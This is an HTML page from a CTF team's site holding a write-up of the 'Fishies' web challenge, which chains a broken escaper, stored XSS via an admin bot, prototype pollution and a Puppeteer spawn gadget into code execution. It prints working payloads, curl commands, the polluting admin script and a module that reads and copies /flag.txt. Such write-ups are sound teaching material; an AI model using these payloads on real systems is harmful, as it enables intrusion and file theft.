@@ -1,0 +1,342 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Fishies · platypwnies 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="A broken HTML escaper gives stored XSS as admin, an unguarded merge pollutes Object.prototype, and Puppeteer's spawn reads executablePath/env off it for RCE." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/platypwnies-2026.html">platypwnies-2026</a> <span aria-hidden="true">/</span> <span>fishies</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>Fishies <span class="page-sub">escaper bug to Puppeteer RCE</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-web">web</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">PP{h1jack1ng_th3_d3bugg3r_w1th_f1sh13s::2Fvfrje9CS9U}</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<blockquote>
+<p><code>PP{h1jack1ng_th3_d3bugg3r_w1th_f1sh13s::2Fvfrje9CS9U}</code></p>
+</blockquote>
+<p><em>Difficulty 3. Four separate bugs have to line up — a broken escaper, the admin bot, prototype pollution, and Puppeteer&#39;s child-process spawn — before a single byte executes.</em></p>
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p>A tiny Express 5 / Handlebars 4.7.10 / Puppeteer 25 web app (&quot;add your own fish, report
+bad ones to the admin&quot;) collapses all the way to RCE. Four bugs stack:</p>
+<ol>
+<li>a <strong>hand-rolled escaper</strong> in <code>server.js</code> that skips the character <em>after</em> every
+escaped <code>&lt;</code>/<code>&gt;</code> — so <code>&lt;&lt;</code> and <code>&gt;&lt;</code> leak a raw <code>&lt;</code> into a <code>{{{ }}}</code> <code>&lt;pre&gt;</code>;</li>
+<li>the admin bot renders attacker ASCII with an httpOnly <code>admin</code> cookie, giving us
+<strong>admin-origin JS</strong> (stored XSS);</li>
+<li>the admin-only <code>PATCH /api/admin/fish/:id/fishData</code> handler calls a recursive
+<code>combine()</code> with <strong>no <code>__proto__</code> guard</strong> → prototype pollution of <code>Object.prototype</code>;</li>
+<li>the app then calls <code>puppeteer.launch()</code>, which <strong>spawns a child process</strong> —
+<code>child_process.spawn</code> reads <code>executablePath</code> and <code>env</code> off the polluted prototype,
+so we point the &quot;browser&quot; at an existing Node shebang script and inject
+<code>NODE_OPTIONS=--import=data:text/javascript,...</code> to run our module as the app user.</li>
+</ol>
+<p>The flag lives at <code>/flag.txt</code> in the container and is never read by the app; our imported
+module reads it, writes a copy under the served <code>static/</code> dir, and also exfiltrates it
+through a second channel.</p>
+<h2 id="solution-exploit"><a class="wu-anchor" href="#solution-exploit" aria-hidden="true">#</a>Solution / Exploit</h2>
+<h3 id="1-the-broken-escaper-stored-xss"><a class="wu-anchor" href="#1-the-broken-escaper-stored-xss" aria-hidden="true">#</a>1. The broken escaper → stored XSS</h3>
+<p><code>server.js</code>:</p>
+<figure class="wu-code" data-lines="10">
+      <figcaption>
+        
+        <span class="wu-code-lang">js</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-js"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">function</span> <span class="hljs-title function_">escape</span>(<span class="hljs-params">value</span>) {</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">  <span class="hljs-keyword">let</span> escaped = <span class="hljs-title class_">String</span>(value);</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">  <span class="hljs-keyword">for</span> (<span class="hljs-keyword">let</span> index = <span class="hljs-number">0</span>; index &lt; escaped.<span class="hljs-property">length</span>; index++) {</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">    <span class="hljs-keyword">const</span> replacement = escaped[index] === <span class="hljs-string">&#x27;&lt;&#x27;</span> ? <span class="hljs-string">&#x27;&amp;lt;&#x27;</span> : escaped[index] === <span class="hljs-string">&#x27;&gt;&#x27;</span> ? <span class="hljs-string">&#x27;&amp;gt;&#x27;</span> : <span class="hljs-literal">null</span>;</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">    <span class="hljs-keyword">if</span> (!replacement) <span class="hljs-keyword">continue</span>;</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">    escaped = escaped.<span class="hljs-title function_">slice</span>(<span class="hljs-number">0</span>, index) + replacement + escaped.<span class="hljs-title function_">slice</span>(index + <span class="hljs-number">1</span>);</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">    index += replacement.<span class="hljs-property">length</span>;   <span class="hljs-comment">// <span class="hljs-doctag">BUG:</span> skips the char now sitting right after the replacement</span></span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">  }</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc">  <span class="hljs-keyword">return</span> escaped;</span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc">}</span></span></code></pre>
+      
+    </figure><p>A <code>&lt;</code> becomes the 4-char <code>&amp;lt;</code>, which shifts the following character to <code>index+4</code>; the
+manual <code>index += 4</code> plus the loop&#39;s <code>index++</code> resumes at <code>index+5</code>, so <strong>the original
+character immediately after a replaced <code>&lt;</code>/<code>&gt;</code> is never inspected</strong>. Hand-trace:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-text">escape(&quot;&lt;&lt;&quot;) -&gt; &quot;&amp;lt;&lt;&quot;     (second &lt; survives raw)
+escape(&quot;&lt;&gt;&quot;) -&gt; &quot;&amp;lt;&gt;&quot;     (the &gt; survives raw)</code></pre>
+      
+    </figure><p><code>fishView()</code> sets <code>reviewAscii = escape(fish.ascii)</code>, and <code>templates/index.html</code> renders
+it <strong>unescaped</strong> inside a <code>&lt;pre&gt;</code>:</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">hbs</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-hbs">&lt;pre class=&quot;fish-detail__ascii&quot;&gt;{{{reviewAscii}}}&lt;/pre&gt;</code></pre>
+      
+    </figure><p>So attacker-controlled <code>ascii</code> injects a raw HTML tag:</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-text">&lt;&lt;img src=x onerror=alert(1)//&lt;&gt;</code></pre>
+      
+    </figure><p><code>&lt;&lt;</code> → raw <code>&lt;</code>; the trailing <code>&lt;&gt;</code> supplies the raw <code>&gt;</code> that closes the tag and the stray
+<code>&lt;</code> is swallowed by the JS <code>//</code> comment. Result element:
+<code>&lt;img src=x onerror=&quot;alert(1)//&lt;&quot;&gt;</code>.</p>
+<h3 id="2-trigger-the-admin-bot"><a class="wu-anchor" href="#2-trigger-the-admin-bot" aria-hidden="true">#</a>2. Trigger — the admin bot</h3>
+<p><code>POST /api/fish</code> stores the ascii (any anonymous visitor). <code>POST /api/fish/:id/report</code>
+makes the Puppeteer bot visit <code>http://127.0.0.1:80/#fish&lt;id&gt;</code> <strong>with the httpOnly <code>admin</code>
+cookie set</strong>; <code>openFishFromHash()</code> clones the server-rendered <code>&lt;template id=&quot;fish-&lt;id&gt;&quot;&gt;</code>
+into the dialog and our <code>&lt;img onerror&gt;</code> fires — as admin, same origin (so <code>fetch()</code>
+carries the cookie automatically even though it is httpOnly).</p>
+<h3 id="3-admin-prototype-pollution"><a class="wu-anchor" href="#3-admin-prototype-pollution" aria-hidden="true">#</a>3. Admin → prototype pollution</h3>
+<figure class="wu-code" data-lines="19">
+      <figcaption>
+        
+        <span class="wu-code-lang">js</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-js"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">app.<span class="hljs-title function_">patch</span>(<span class="hljs-string">&#x27;/api/admin/fish/:id/fishData&#x27;</span>, requireAdmin, <span class="hljs-function">(<span class="hljs-params">req, res</span>) =&gt;</span> {</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">  <span class="hljs-keyword">const</span> fish = fishes.<span class="hljs-title function_">get</span>(<span class="hljs-title class_">Number</span>(req.<span class="hljs-property">params</span>.<span class="hljs-property">id</span>));</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">  <span class="hljs-keyword">if</span> (!fish) <span class="hljs-keyword">return</span> res.<span class="hljs-title function_">status</span>(<span class="hljs-number">404</span>).<span class="hljs-title function_">send</span>(<span class="hljs-string">&#x27;fish not found&#x27;</span>);</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">  <span class="hljs-title function_">combine</span>(fish.<span class="hljs-property">fishData</span>, req.<span class="hljs-property">body</span>);      <span class="hljs-comment">// recursive, no __proto__ guard</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">  res.<span class="hljs-title function_">type</span>(<span class="hljs-string">&#x27;text&#x27;</span>).<span class="hljs-title function_">send</span>(<span class="hljs-string">&#x27;fish data updated&#x27;</span>);</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">});</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc"><span class="hljs-keyword">function</span> <span class="hljs-title function_">combine</span>(<span class="hljs-params">target, source</span>) {</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc">  <span class="hljs-keyword">if</span> (!<span class="hljs-title function_">obj</span>(target) || !<span class="hljs-title function_">obj</span>(source)) <span class="hljs-keyword">return</span> target;</span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc">  <span class="hljs-keyword">for</span> (<span class="hljs-keyword">const</span> key <span class="hljs-keyword">of</span> <span class="hljs-title class_">Object</span>.<span class="hljs-title function_">keys</span>(source)) {</span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc">    <span class="hljs-keyword">if</span> (<span class="hljs-title function_">obj</span>(source[key])) {</span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc">      <span class="hljs-keyword">if</span> (!target[key]) target[key] = {};</span></span>
+<span class="wu-line" data-line="13"><span class="wu-ln">13</span><span class="wu-lc">      <span class="hljs-title function_">combine</span>(target[key], source[key]);</span></span>
+<span class="wu-line" data-line="14"><span class="wu-ln">14</span><span class="wu-lc">    } <span class="hljs-keyword">else</span> {</span></span>
+<span class="wu-line" data-line="15"><span class="wu-ln">15</span><span class="wu-lc">      target[key] = source[key];</span></span>
+<span class="wu-line" data-line="16"><span class="wu-ln">16</span><span class="wu-lc">    }</span></span>
+<span class="wu-line" data-line="17"><span class="wu-ln">17</span><span class="wu-lc">  }</span></span>
+<span class="wu-line" data-line="18"><span class="wu-ln">18</span><span class="wu-lc">  <span class="hljs-keyword">return</span> target;</span></span>
+<span class="wu-line" data-line="19"><span class="wu-ln">19</span><span class="wu-lc">}</span></span></code></pre>
+      
+    </figure><p><code>JSON.parse(&#39;{&quot;__proto__&quot;:{...}}&#39;)</code> creates an <strong>own</strong> <code>__proto__</code> data property, so
+<code>Object.keys</code> yields it. <code>obj(source[&#39;__proto__&#39;])</code> is true, <code>target[&#39;__proto__&#39;]</code>
+resolves to <code>Object.prototype</code> (truthy, so it is not replaced) and <code>combine</code> recurses
+straight into <code>Object.prototype</code>, writing arbitrary keys globally.</p>
+<h3 id="4-prototype-pollution-rce-via-puppeteer39s-spawn"><a class="wu-anchor" href="#4-prototype-pollution-rce-via-puppeteer39s-spawn" aria-hidden="true">#</a>4. Prototype pollution → RCE via Puppeteer&#39;s spawn</h3>
+<p>Every report spawns a child: <code>puppeteer.launch(...)</code> → <code>child_process.spawn(...)</code>. Two
+options are read from <code>Object.prototype</code> on that path:</p>
+<ul>
+<li><code>executablePath</code> — <code>ChromeLauncher.computeLaunchArguments</code> destructures it from an
+options object that has <strong>no own</strong> <code>executablePath</code>, so the polluted value wins
+(it must pass <code>existsSync</code>).</li>
+<li><code>env</code> — <code>BrowserLauncher.launch</code> only does <code>env = process.env</code> when
+<code>options.env === undefined</code>; a polluted <code>Object.prototype.env</code> wins and is passed
+straight to <code>spawn</code>.</li>
+</ul>
+<p><code>Object.prototype.shell</code> does <strong>not</strong> work here (Node&#39;s <code>normalizeSpawnArguments</code> uses a
+null-prototype copy of options), so the classic unquoted-<code>--user-data-dir=</code> shell trick
+is dead. Instead we point <code>executablePath</code> at an existing <strong>JS shebang script</strong>:
+<code>/usr/local/bin/npm</code> (symlink to <code>npm-cli.js</code>, <code>#!/usr/bin/env node</code>). The kernel then
+runs <code>/usr/bin/env node &lt;npm-cli.js&gt; &lt;chrome flags&gt;</code>, and because we control the whole
+child environment we set:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-text">PATH=/usr/local/bin:/usr/bin:/bin
+NODE_OPTIONS=--import=data:text/javascript,&lt;percent-encoded JS&gt;</code></pre>
+      
+    </figure><p>The Chrome flags arrive as <strong>script argv</strong> (not node options), so node starts normally,
+processes <code>NODE_OPTIONS</code>, and executes our module via <code>--import</code> — as the <code>node</code> user,
+inside the app container.</p>
+<h3 id="5-putting-it-together"><a class="wu-anchor" href="#5-putting-it-together" aria-hidden="true">#</a>5. Putting it together</h3>
+<p>Attacker (no auth) adds a fish and reports it:</p>
+<figure class="wu-code" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">curl -s -XPOST <span class="hljs-variable">$T</span>/api/fish -H <span class="hljs-string">&#x27;Content-Type: application/json&#x27;</span> \</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">  -d <span class="hljs-string">&#x27;{&quot;ascii&quot;:&quot;&lt;&lt;img src=x onerror=\&quot;(function(){ /* admin JS, see exploit script */ })()\&quot;&gt;&gt;&quot;}&#x27;</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">curl -s -XPOST <span class="hljs-variable">$T</span>/api/fish/&lt;<span class="hljs-built_in">id</span>&gt;/report</span></span></code></pre>
+      
+    </figure><p>The admin JS runs once as admin and does two things (full source in
+<code>fishies_exploit.js</code>):</p>
+<figure class="wu-code" data-lines="15">
+      <figcaption>
+        
+        <span class="wu-code-lang">js</span>
+        <button type="button" class="wu-copy" data-copy="#code-8" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-8"><code class="language-js"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment">// 1) pollute Object.prototype via the admin PATCH</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-title function_">fetch</span>(<span class="hljs-string">&#x27;/api/admin/fish/1/fishData&#x27;</span>, {</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">  <span class="hljs-attr">method</span>: <span class="hljs-string">&#x27;PATCH&#x27;</span>,</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">  <span class="hljs-attr">headers</span>: {<span class="hljs-string">&#x27;Content-Type&#x27;</span>: <span class="hljs-string">&#x27;application/json&#x27;</span>},</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">  <span class="hljs-attr">body</span>: <span class="hljs-title class_">JSON</span>.<span class="hljs-title function_">stringify</span>({<span class="hljs-attr">__proto__</span>: {</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">    <span class="hljs-attr">executablePath</span>: <span class="hljs-string">&#x27;/usr/local/bin/npm&#x27;</span>,</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">    <span class="hljs-attr">env</span>: {</span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">      <span class="hljs-attr">PATH</span>: <span class="hljs-string">&#x27;/usr/local/bin:/usr/bin:/bin&#x27;</span>,</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc">      <span class="hljs-attr">NODE_OPTIONS</span>: <span class="hljs-string">&#x27;--import=data:text/javascript,&#x27;</span> + encJS,</span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc">    },</span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc">  }}),</span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc">})</span></span>
+<span class="wu-line" data-line="13"><span class="wu-ln">13</span><span class="wu-lc"><span class="hljs-comment">// 2) re-trigger puppeteer.launch() so the polluted options are consumed,</span></span></span>
+<span class="wu-line" data-line="14"><span class="wu-ln">14</span><span class="wu-lc"><span class="hljs-comment">//    which spawns `/usr/bin/env node ...` and runs our --import module</span></span></span>
+<span class="wu-line" data-line="15"><span class="wu-ln">15</span><span class="wu-lc">.<span class="hljs-title function_">then</span>(<span class="hljs-function">() =&gt;</span> <span class="hljs-title function_">fetch</span>(<span class="hljs-string">&#x27;/api/fish/1/report&#x27;</span>, {<span class="hljs-attr">method</span>: <span class="hljs-string">&#x27;POST&#x27;</span>}));</span></span></code></pre>
+      
+    </figure><p>The imported module:</p>
+<figure class="wu-code" data-lines="7">
+      <figcaption>
+        
+        <span class="wu-code-lang">js</span>
+        <button type="button" class="wu-copy" data-copy="#code-9" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-9"><code class="language-js"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">const</span> fs = <span class="hljs-keyword">await</span> <span class="hljs-keyword">import</span>(<span class="hljs-string">&#x27;node:fs&#x27;</span>);</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-keyword">const</span> d = fs.<span class="hljs-title function_">readFileSync</span>(<span class="hljs-string">&#x27;/flag.txt&#x27;</span>, <span class="hljs-string">&#x27;utf8&#x27;</span>);</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">fs.<span class="hljs-title function_">writeFileSync</span>(<span class="hljs-string">&#x27;/app/static/flagout.txt&#x27;</span>, d);           <span class="hljs-comment">// channel 1: static file</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"><span class="hljs-keyword">await</span> <span class="hljs-title function_">fetch</span>(<span class="hljs-string">&#x27;http://127.0.0.1/api/fish&#x27;</span>, {                 <span class="hljs-comment">// channel 2: post back as a fish</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">  <span class="hljs-attr">method</span>: <span class="hljs-string">&#x27;POST&#x27;</span>, <span class="hljs-attr">headers</span>: {<span class="hljs-string">&#x27;Content-Type&#x27;</span>: <span class="hljs-string">&#x27;application/json&#x27;</span>},</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">  <span class="hljs-attr">body</span>: <span class="hljs-title class_">JSON</span>.<span class="hljs-title function_">stringify</span>({<span class="hljs-attr">ascii</span>: d, <span class="hljs-attr">fishData</span>: {}}),</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">});</span></span></code></pre>
+      
+    </figure><p>Channel 1 (<code>GET /static/flagout.txt</code>) is the reliable one:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-10" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-10"><code class="language-text">$ curl -s $T/static/flagout.txt
+PP{h1jack1ng_th3_d3bugg3r_w1th_f1sh13s::2Fvfrje9CS9U}</code></pre>
+      
+    </figure><h2 id="flags"><a class="wu-anchor" href="#flags" aria-hidden="true">#</a>Flag(s)</h2>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-11" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-11"><code class="language-text">PP{h1jack1ng_th3_d3bugg3r_w1th_f1sh13s::2Fvfrje9CS9U}</code></pre>
+      
+    </figure><h2 id="notes-pitfalls"><a class="wu-anchor" href="#notes-pitfalls" aria-hidden="true">#</a>Notes / Pitfalls</h2>
+<ul>
+<li><strong><code>shell</code> won&#39;t work.</strong> The obvious PP→spawn gadget (<code>Object.prototype.shell=/bin/sh</code>)
+is neutralised because Node copies options into a null-prototype object before
+<code>normalizeSpawnArguments</code>. The <code>executablePath</code>+<code>env</code>+<code>NODE_OPTIONS</code> route is what
+actually lands.</li>
+<li><strong><code>executablePath</code> must exist.</strong> It is only used if it passes <code>existsSync</code>, so pick a
+real file on disk — <code>/usr/local/bin/npm</code> is ideal: it exists <em>and</em> it is a shebang
+script, i.e. the kernel will hand it to <code>node</code>.</li>
+<li><strong>Non-standard <code>&lt;</code>/<code>&gt;</code> in the payload.</strong> The raw tag needs a bare <code>&lt;</code> and <code>&gt;</code> while the
+escaper is still in play: get them from <code>&lt;&lt;</code> and <code>&lt;&gt;</code>. Inside the JS use single-quoted
+strings and <code>\x22</code> for JSON quotes so the double-quoted <code>onerror=</code> attribute is never
+broken.</li>
+<li><strong>The SSRF is a decoy.</strong> <code>POST /api/admin/fetch</code> is admin-only and loopback-only — it
+can only reach the app on port 80 (<code>127.0.0.1</code>/<code>localhost</code>, <code>http:</code> only). No inspector
+is reachable (9229/9222 refused); it is a dead end for file read.</li>
+<li><strong>Bot timing.</strong> <code>visitFish</code> sleeps 20 s after navigation, so the injected JS has a
+generous window; the report returns immediately (&quot;review queued&quot;) while the bot runs.</li>
+<li>Payload size is capped at 2000 chars for <code>ascii</code>; the percent-encoded <code>data:</code> URL must
+fit in <code>NODE_OPTIONS</code> — keep the module small.</li>
+</ul>
+
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#summary">Summary</a></li><li><a href="#solution-exploit">Solution / Exploit</a><ol class="wu-toc-sub"><li><a href="#1-the-broken-escaper-stored-xss">1. The broken escaper → stored XSS</a></li><li><a href="#2-trigger-the-admin-bot">2. Trigger — the admin bot</a></li><li><a href="#3-admin-prototype-pollution">3. Admin → prototype pollution</a></li><li><a href="#4-prototype-pollution-rce-via-puppeteer39s-spawn">4. Prototype pollution → RCE via Puppeteer&#39;s spawn</a></li><li><a href="#5-putting-it-together">5. Putting it together</a></li></ol></li><li><a href="#flags">Flag(s)</a></li><li><a href="#notes-pitfalls">Notes / Pitfalls</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev" href="diceware.html"><span class="wu-pager-dir">&larr; Previous</span><span class="wu-pager-name">Diceware</span></a>
+    <a class="wu-pager-link wu-pager-next" href="flack-safety.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">Flack Safety</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
